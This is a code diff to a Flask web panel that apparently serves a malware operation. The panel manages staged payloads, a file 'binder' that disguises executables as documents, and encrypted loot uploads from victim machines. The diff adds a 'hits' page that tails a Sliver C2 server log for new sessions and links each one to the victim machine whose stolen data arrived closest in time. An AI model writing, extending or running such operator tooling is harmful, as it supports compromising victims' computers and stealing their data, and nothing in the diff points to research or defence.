@@ -33,6 +33,8 @@ import urllib.parse
 import urllib.request
 import uuid
 import zipfile
+from datetime import datetime, timezone
+from zoneinfo import ZoneInfo
 from pathlib import Path
 
 from flask import (Flask, Response, abort, flash, redirect, render_template,
@@ -53,6 +55,16 @@ LOOT_SERIAL_RE = re.compile(r"^[0-9A-Fa-f]{8}$")
 LOOT_STAMP_RE = re.compile(r"^[0-9]{8}_[0-9]{6}$")
 FILES = {"stage1.bin", "stage1.exe", "stage2.bin", "host.exe", "payload.dll", "manifest.txt", "collector.exe"}
 BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "mp4", "xml", "ppt", "exe", "scr", "jar"}
+# Hits: new sliver sessions, tailed read-only from the server log. Nothing
+# here talks to sliver or writes to its state - it just watches the log file.
+SLIVER_LOG = Path("/root/.sliver/logs/sliver.log")
+HITS_FILE = ROOT / "logs" / "hits.json"
+HITS_MAX = 5000
+HITS_MATCH_WINDOW = 900     # seconds: how close a loot upload must be to a hit
+SOFIA = ZoneInfo("Europe/Sofia")
+SESSION_RE = re.compile(
+    r"\[(\d{4}-\d{2}-\d{2}T\d{2}:\d{2}:\d{2})Z\].*?Started new session.*?id: ([0-9a-f]+)")
+
 LOOT_MAGIC = b"LOOT01"
 LOOT_NONCE_LEN = 12
 LOOT_TAG_LEN = 16
@@ -999,6 +1011,129 @@ def loot_upload(build, serial, stamp):
     return "", 201
 
 
+# --- hits -----------------------------------------------------------------
+# A "hit" is a new sliver session. The panel only tails the server log: it
+# never talks to sliver, so it cannot interfere with a running session.
+
+_hits_lock = threading.Lock()
+
+
+def _hits_load() -> list:
+    try:
+        data = json.loads(HITS_FILE.read_text())
+        return data if isinstance(data, list) else []
+    except (OSError, ValueError):
+        return []
+
+
+def _hits_save(hits: list) -> None:
+    try:
+        HITS_FILE.parent.mkdir(parents=True, exist_ok=True)
+        tmp = HITS_FILE.with_suffix(".tmp")
+        tmp.write_text(json.dumps(hits[-HITS_MAX:], indent=1))
+        os.replace(tmp, HITS_FILE)
+    except OSError:
+        pass
+
+
+def _hits_append(session_id: str, ts: float) -> None:
+    with _hits_lock:
+        hits = _hits_load()
+        if any(h.get("session") == session_id for h in hits):
+            return
+        hits.append({"session": session_id, "ts": ts, "name": "", "serial": ""})
+        _hits_save(hits)
+
+
+def hits_watcher() -> None:
+    """Daemon: tail sliver.log for new sessions, read-only, 5 s poll.
+
+    Bounded by design - it only ever reads the bytes appended since the last
+    pass (last 5 MB on first run) and keeps the newest HITS_MAX records.
+    """
+    offset = 0
+    partial = b""
+    try:
+        offset = max(0, SLIVER_LOG.stat().st_size - 5 * 1024 * 1024)
+    except OSError:
+        pass
+    while True:
+        try:
+            size = SLIVER_LOG.stat().st_size
+            if size < offset:
+                offset, partial = 0, b""
+            if size > offset:
+                with open(SLIVER_LOG, "rb") as f:
+                    f.seek(offset)
+                    chunk = f.read(size - offset)
+                offset = size
+                lines = (partial + chunk).split(b"\n")
+                partial = lines.pop()
+                for line in lines:
+                    m = SESSION_RE.search(line.decode("utf-8", "replace"))
+                    if not m:
+                        continue
+                    ts = datetime.strptime(m.group(1), "%Y-%m-%dT%H:%M:%S") \
+                        .replace(tzinfo=timezone.utc).timestamp()
+                    _hits_append(m.group(2), ts)
+        except OSError:
+            pass
+        time.sleep(5)
+
+
+def _nearest_machine(ts: float, machines: list) -> tuple:
+    """(name, serial) of the loot machine uploaded closest to the hit time."""
+    best = None
+    for m in machines:
+        newest = m.get("newest") or 0
+        if not newest:
+            continue
+        delta = abs(newest - ts)
+        if delta <= HITS_MATCH_WINDOW and (best is None or delta < best[0]):
+            best = (delta, m)
+    if best is None:
+        return ("", "")
+    m = best[1]
+    return (m.get("name") or "", m.get("serial") or "")
+
+
+def hits_entries() -> list:
+    machines = loot_machines()   # outside the lock: it can decrypt blobs
+    with _hits_lock:
+        hits = _hits_load()
+        changed = False
+        for h in hits:
+            if h.get("resolved"):
+                continue
+            name, serial = _nearest_machine(float(h.get("ts") or 0), machines)
+            h["name"], h["serial"], h["resolved"] = name, serial, True
+            changed = True
+        if changed:
+            _hits_save(hits)
+    out = []
+    for h in hits:
+        entry = dict(h)
+        try:
+            entry["when"] = datetime.fromtimestamp(float(h["ts"]), SOFIA) \
+                .strftime("%Y-%m-%d %H:%M:%S %Z")
+        except (KeyError, ValueError, OSError):
+            entry["when"] = "?"
+        if h.get("name"):
+            entry["label"] = h["name"] + (f" ({h['serial']})" if h.get("serial") else "")
+        elif h.get("serial"):
+            entry["label"] = f"Machine {h['serial']}"
+        else:
+            entry["label"] = "unknown machine"
+        out.append(entry)
+    return sorted(out, key=lambda h: float(h.get("ts") or 0), reverse=True)
+
+
+@app.route("/hits")
+@login_required
+def hits():
+    return render_template("hits.html", entries=hits_entries())
+
+
 @app.route("/loot")
 @login_required
 def loot():
@@ -1354,4 +1489,5 @@ def forbidden(_):
 if __name__ == "__main__":
     # Threaded: a rotate or binder build holds its request for a minute or
     # more, and the single-threaded dev server made the whole UI look hung.
+    threading.Thread(target=hits_watcher, daemon=True).start()
     app.run(host="127.0.0.1", port=8080, threaded=True)
